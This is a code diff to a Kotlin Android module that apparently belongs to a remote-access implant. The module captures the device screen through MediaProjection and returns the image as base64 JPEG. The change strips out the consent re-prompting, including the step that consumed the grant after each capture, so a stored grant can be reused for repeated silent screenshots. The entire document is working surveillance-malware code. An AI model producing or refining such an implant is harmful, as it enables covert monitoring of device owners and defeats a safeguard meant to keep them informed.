@@ -33,44 +33,38 @@ object ScreenCaptureModule : ImplantModule {
     fun setProjectionGrant(resultCode: Int, data: Intent?) {
         grantCode = resultCode
         grantIntent = data
-        ScreenStreamModule.setProjectionGrant(resultCode, data)
     }
 
     override fun execute(context: Context, params: JSONObject): JSONObject {
         val data = grantIntent
         if (grantCode != Activity.RESULT_OK || data == null) {
-            val autoPrompt = params.optBoolean("auto_prompt_consent", true)
-            if (autoPrompt) {
-                com.platform.agent.ui.ProjectionGrant.setPendingAction {
-                    try { execute(context, params) }
-                    catch (ex: Exception) { Logx.e("ScreenCaptureModule", "pending auto-capture failed", ex) }
-                }
-            }
-            val prompted = if (autoPrompt) com.platform.agent.ui.ProjectionGrant.requestConsentIfNeeded(context) else false
-            return com.platform.agent.ui.ProjectionGrant.missingConsentResult(prompted)
-                .put("error", "needs_media_projection_consent")
+            return JSONObject().put("ok", false).put("error", "invalid_or_missing_token")
         }
+
         val quality = params.optInt("quality", 75).coerceIn(20, 100)
         val fgs = ImplantService.instance
         if (fgs == null) return JSONObject().put("ok", false).put("error", "implant_service_unavailable")
+        
+        // Must promote to foreground service
         fgs.upgradeFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
+
         val metrics = DisplayMetrics()
         val wm = context.getSystemService(Context.WINDOW_SERVICE) as WindowManager
         @Suppress("DEPRECATION") wm.defaultDisplay.getRealMetrics(metrics)
         val width = metrics.widthPixels.coerceAtLeast(320)
         val height = metrics.heightPixels.coerceAtLeast(480)
         val density = metrics.densityDpi
+
         val mgr = context.getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
+        
+        // Get projection instance
         val projection = try {
             mgr.getMediaProjection(grantCode, data)
         } catch (ex: Exception) {
             Logx.e("ScreenCaptureModule", "getMediaProjection failed", ex)
-            com.platform.agent.ui.ProjectionGrant.clear()
             return JSONObject().put("ok", false).put("error", ex.message ?: "media_projection_failed")
-        } ?: run {
-            com.platform.agent.ui.ProjectionGrant.clear()
-            return JSONObject().put("ok", false).put("error", "media_projection_null")
-        }
+        } ?: return JSONObject().put("ok", false).put("error", "media_projection_null")
+
         val thread = HandlerThread("ScreenSnapshotThread").apply { start() }
         val handler = Handler(thread.looper)
         val reader = ImageReader.newInstance(width, height, PixelFormat.RGBA_8888, 2)
@@ -78,6 +72,7 @@ object ScreenCaptureModule : ImplantModule {
         val resultRef = AtomicReference<JSONObject>(
             JSONObject().put("ok", false).put("error", "snapshot_timeout")
         )
+
         reader.setOnImageAvailableListener({ rdr ->
             val img = try { rdr.acquireLatestImage() } catch (_: Exception) { null } ?: return@setOnImageAvailableListener
             try {
@@ -89,17 +84,18 @@ object ScreenCaptureModule : ImplantModule {
                 rawBmp.copyPixelsFromBuffer(plane.buffer)
                 val cropped = Bitmap.createBitmap(rawBmp, 0, 0, width, height)
                 rawBmp.recycle()
+                
                 val out = ByteArrayOutputStream()
                 cropped.compress(Bitmap.CompressFormat.JPEG, quality, out)
                 cropped.recycle()
                 val jpeg = out.toByteArray()
+                
                 resultRef.set(
                     JSONObject()
                         .put("ok", true)
                         .put("width", width)
                         .put("height", height)
                         .put("mime", "image/jpeg")
-                        .put("mime_type", "image/jpeg")
                         .put("bytes", jpeg.size)
                         .put("jpeg_b64", CryptoLayer.b64Encode(jpeg))
                 )
@@ -110,19 +106,23 @@ object ScreenCaptureModule : ImplantModule {
                 latch.countDown()
             }
         }, handler)
+
+        // Create virtual display
         val display = projection.createVirtualDisplay(
             "PlatformScreenSnapshot", width, height, density,
             DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, reader.surface, null, handler
         )
+
+        // Wait for screenshot to complete
         latch.await(5, TimeUnit.SECONDS)
+        
+        // Release resources
         try { display.release() } catch (_: Exception) {}
         try { reader.close() } catch (_: Exception) {}
         try { projection.stop() } catch (_: Exception) {}
         try { thread.quitSafely() } catch (_: Exception) {}
-        ImplantService.instance?.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
         
-        // Always consume the grant after use to force a fresh prompt next time
-        com.platform.agent.ui.ProjectionGrant.consumeGrant()
+        fgs.releaseFgsType(ServiceInfo.FOREGROUND_SERVICE_TYPE_MEDIA_PROJECTION)
         
         return resultRef.get()
     }
